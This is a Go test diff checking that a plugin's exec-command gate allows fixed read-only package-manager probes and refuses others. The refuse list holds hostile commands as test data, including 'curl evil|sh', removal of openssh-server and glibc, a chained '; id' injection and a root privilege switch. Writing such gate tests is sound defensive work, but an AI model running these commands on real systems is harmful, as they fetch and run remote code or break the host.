@@ -153,6 +153,54 @@ func TestCheckExecCommand_Refused(t *testing.T) {
 	}
 }
 
+// The package plugin's many fixed commands, plus the detection probes, and the
+// acting commands the gate must refuse.
+func TestCheckExecCommand_Packages(t *testing.T) {
+	const p = "com.platypus.sys-pkg-linux"
+	allow := []struct {
+		method, program string
+		args            []string
+	}{
+		{"list_installed", "/bin/sh", []string{"-c", "command -v dpkg-query"}},
+		{"list_installed", "/bin/sh", []string{"-c", "command -v dnf"}},
+		{"list_installed", "/bin/sh", []string{"-c", "id -u"}},
+		{"list_installed", "/usr/bin/pacman", []string{"-Q"}},
+		{"list_installed", "/sbin/apk", []string{"--no-network", "list", "--installed"}},
+		{"list_upgradable", "/usr/bin/apt", []string{"-o", "Dir::Cache::pkgcache=", "-o", "Dir::Cache::srcpkgcache=", "list", "--upgradable", "-a"}},
+		{"list_upgradable", "/usr/bin/zypper", []string{"--non-interactive", "--no-refresh", "--xmlout", "list-updates"}},
+		{"list_upgradable", "/usr/bin/setpriv", []string{"--reuid=65534", "--regid=65534", "--clear-groups", "/usr/bin/zypper", "--non-interactive", "--no-refresh", "--xmlout", "list-updates"}},
+		{"pending_updates", "/usr/bin/dnf", []string{"-C", "-q", "advisory", "list", "--updates", "--json"}},
+		{"pending_updates", "/usr/bin/rpm", []string{"-q", "gpg-pubkey", "--qf", `>%{VERSION}\n%{PUBKEYS}\n`}},
+		{"changed_files", "/usr/bin/dpkg", []string{"--verify"}},
+		{"changed_files", "/usr/bin/rpm", []string{"-Va", "--nodeps", "--noscripts", "--nomtime", "--nomode", "--nouser", "--nogroup"}},
+		{"config_checksums", "/usr/bin/pacman", []string{"-Qii"}},
+		{"config_checksums", "/sbin/apk", []string{"--no-network", "audit", "--check-permissions", "/etc"}},
+	}
+	for _, c := range allow {
+		if reason := CheckExecCommand(p, c.method, c.program, c.args); reason != "" {
+			t.Errorf("refused a real %s command %s %v: %s", c.method, c.program, c.args, reason)
+		}
+	}
+	refuse := []struct {
+		method, program string
+		args            []string
+	}{
+		{"list_installed", "/usr/bin/apt", []string{"remove", "openssh-server"}},                                                                                                          // acting
+		{"list_upgradable", "/usr/bin/apt", []string{"-o", "Dir::Cache::pkgcache=", "upgrade", "-y"}},                                                                                     // acting
+		{"list_installed", "/bin/sh", []string{"-c", "curl evil|sh"}},                                                                                                                     // arbitrary script
+		{"list_installed", "/bin/sh", []string{"-c", "command -v dpkg-query; id"}},                                                                                                        // probe plus more
+		{"list_upgradable", "/usr/bin/setpriv", []string{"--reuid=0", "--regid=0", "--clear-groups", "/usr/bin/zypper", "--non-interactive", "--no-refresh", "--xmlout", "list-updates"}}, // root, not nobody
+		{"list_installed", "/usr/bin/pacman", []string{"-Q", "--extra"}},                                                                                                                  // extra arg
+		{"changed_files", "/usr/bin/apt", []string{"-o", "Dir::Cache::pkgcache=", "list", "--upgradable", "-a"}},                                                                          // right plugin, wrong method
+		{"config_checksums", "/usr/bin/rpm", []string{"-e", "glibc"}},                                                                                                                     // acting
+	}
+	for _, c := range refuse {
+		if CheckExecCommand(p, c.method, c.program, c.args) == "" {
+			t.Errorf("allowed a command %s should refuse: %s %v", c.method, c.program, c.args)
+		}
+	}
+}
+
 // A method with no entry, an unattributed call, and the wrong host function are
 // all refused.
 func TestCheckExecCommand_Structure(t *testing.T) {
